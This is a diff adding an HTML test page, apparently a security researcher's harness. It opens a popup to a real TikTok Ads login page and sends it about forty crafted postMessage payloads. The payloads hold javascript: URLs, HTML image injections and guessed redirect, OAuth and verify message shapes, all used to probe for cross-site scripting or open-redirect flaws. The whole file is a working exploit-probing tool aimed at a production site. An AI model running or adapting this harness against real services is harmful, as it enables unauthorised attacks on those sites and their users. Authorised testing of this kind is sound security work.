@@ -1,0 +1,74 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>z27416 postMessage harness</title>
+<body>
+<h1>z27416 harness</h1>
+<pre id="s"></pre>
+<button id="b" onclick="go()">open+spray</button>
+<script>
+var out=document.getElementById('s');
+function log(m){out.textContent += '\n'+m;}
+var pop=null;
+var M='javascript:window.__z27416pm=1//';
+function go(){
+  pop=window.open('https://ads.tiktok.com/i18n/login?lang=xx','z27416pop','width=1200,height=900');
+  log('opened '+!!pop+' origin='+location.origin);
+  setTimeout(spray,6000);
+}
+var shapes=[
+ 'flowTokensFormData',
+ '{"flowTokensFormData":"'+M+'"}',
+ {type:'flowTokensFormData',data:M},
+ {type:'flowTokensFormData',flowTokensFormData:M},
+ {type:'flowTokensFormData',payload:{flowTokensFormData:M}},
+ {flowTokensFormData:M},
+ {module:'shopify',event:'get_shop_detail'},
+ {module:'shopify',event:'shop_detail',domain:'x',email:'a@b.c'},
+ {module:'shopify',event:'shop_detail',domain:'<img src=x id=z27416pm1>',email:'<img src=x id=z27416pm2>'},
+ {module:'simulator',event:'verify'},
+ {module:'simulator',event:'verify',type:'verify'},
+ {module:'simulator',event:'verify',url:M},
+ {module:'simulator',event:'verify',data:{url:M}},
+ {source:'simulator',module:'simulator',event:'verify',url:M},
+ {type:'oauth',code:'x',state:M},
+ {type:'oauth',code:'x',state:'{"redirect_url":"'+M+'","winSearch":"{\\"redirect_url\\":\\"'+M+'\\"}"}'},
+ {type:'auth',event:'login_success',url:M},
+ {event:'message',type:'login',payload:{redirect:M}},
+ {type:'redirect',url:M},
+ {type:'navigate',url:M},
+ {action:'redirect',url:M},
+ {type:'devtool',event:'open',url:M},
+ {type:'sso',event:'login',redirect:M},
+ {type:'login',event:'success',redirect_url:M},
+ {event:'verify',module:'simulator',url:M},
+ {'simulator':{verify:{url:M}}},
+ {data:{type:'flowTokensFormData',flowTokensFormData:M}},
+ {type:'flowTokensFormData',data:{flowTokensFormData:M}},
+ 'javascript:window.__z27416pm=1//',
+ '<img src=x id=z27416pm0>',
+ {type:'redirect_url',value:M},
+ {type:'signup',signup:M},
+ {type:'signin',signin:M},
+ {command:'navigate',url:M},
+ {type:'auth-sdk',method:'verify',params:{url:M}},
+ {type:'tiktok-auth',event:'verify',url:M},
+ {type:'login-i18n-sdk',event:'verify',url:M},
+ {type:'window',action:'open',url:M},
+ {type:'flow',tokens:M},
+ {flowTokens:M},
+ {type:'page',event:'redirect',redirect_url:M},
+ {type:'page',event:'verify',url:M},
+ {type:'page',event:'login_success',url:M}
+];
+function spray(){
+  log('spraying '+shapes.length+' popclosed='+(pop?pop.closed:'null'));
+  shapes.forEach(function(s,i){
+    setTimeout(function(){
+      try{ if(pop){ pop.postMessage(s,'*'); } }catch(e){ log('err '+i+' '+e); }
+    }, i*150);
+  });
+  setTimeout(function(){ log('done'); }, shapes.length*150+500);
+}
+</script>
+</body>
